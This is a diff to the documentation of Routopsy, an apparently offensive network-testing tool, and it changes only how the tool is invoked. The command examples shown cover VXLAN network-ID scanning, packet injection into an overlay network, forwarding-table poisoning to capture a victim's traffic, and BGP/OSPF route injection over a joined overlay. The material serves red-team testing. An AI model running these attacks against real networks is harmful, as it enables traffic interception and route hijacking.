@@ -44,7 +44,7 @@ Routopsy sweeps VNIs with a **VXLAN-encapsulated ARP probe** and watches for a
 reply, which also leaks the responding overlay IP and MAC:
 
 ```bash
-sudo .venv/bin/python main.py --interface eth0 \
+sudo -E uv run routopsy --interface eth0 \
      --vxlan-scan 192.0.2.50 --vxlan-overlay 10.123.123.0/24 --vxlan-vni 1-100,5000
 ```
 ```
@@ -72,11 +72,11 @@ Once a VNI is known, `--vxlan-inject` works that single overlay (pass one
 
 ```bash
 # Prove reachability: encapsulated ICMP echo to the overlay gateway, capture the reply.
-sudo .venv/bin/python main.py --interface eth0 --vxlan-inject 192.0.2.50 \
+sudo -E uv run routopsy --interface eth0 --vxlan-inject 192.0.2.50 \
      --vxlan-vni 5000 --vxlan-reach 10.123.123.1
 
 # Poison the FDB (announce a victim's inner MAC as ours) and listen for what floods in.
-sudo .venv/bin/python main.py --interface eth0 --vxlan-inject 192.0.2.50 \
+sudo -E uv run routopsy --interface eth0 --vxlan-inject 192.0.2.50 \
      --vxlan-vni 5000 --vxlan-overlay 10.123.123.0/24 \
      --vxlan-poison 02:de:ad:be:ef:66 --vxlan-listen 30
 ```
@@ -101,13 +101,13 @@ to it.
 
 ```bash
 # Create a kernel VTEP joined to VNI 5000, with an overlay IP.
-sudo .venv/bin/python main.py --interface eth0 --vxlan-connect 192.0.2.50 \
+sudo -E uv run routopsy --interface eth0 --vxlan-connect 192.0.2.50 \
      --vxlan-vni 5000 --vxlan-local-ip 10.123.123.66/24
 ```
 ```
 [+]vxlan5000 is up with 10.123.123.66/24
 [+]Now peer a routing protocol over the overlay, e.g.:
-      sudo PYTHONPATH=$PWD python main.py --scan --attack --protocol ospf \
+      sudo -E uv run routopsy --scan --attack --protocol ospf \
            --interface vxlan5000 --target <overlay-neighbour> --inject <prefix>
 ```
 
@@ -116,11 +116,11 @@ VTEP's name (`vxlan5000`) is your `--interface`:
 
 ```bash
 # e.g. inject a more-specific over BGP to the overlay peer:
-sudo PYTHONPATH=$PWD python main.py --scan --attack --protocol bgp \
+sudo -E uv run routopsy --scan --attack --protocol bgp \
      --interface vxlan5000 --target 10.123.123.1 --asn 65001 --inject 10.66.66.0/24
 
 # tear the kernel VTEP back down when finished:
-sudo .venv/bin/python main.py --vxlan-connect 192.0.2.50 --vxlan-vni 5000 --vxlan-disconnect
+sudo -E uv run routopsy --vxlan-connect 192.0.2.50 --vxlan-vni 5000 --vxlan-disconnect
 ```
 
 ### Two caveats worth knowing
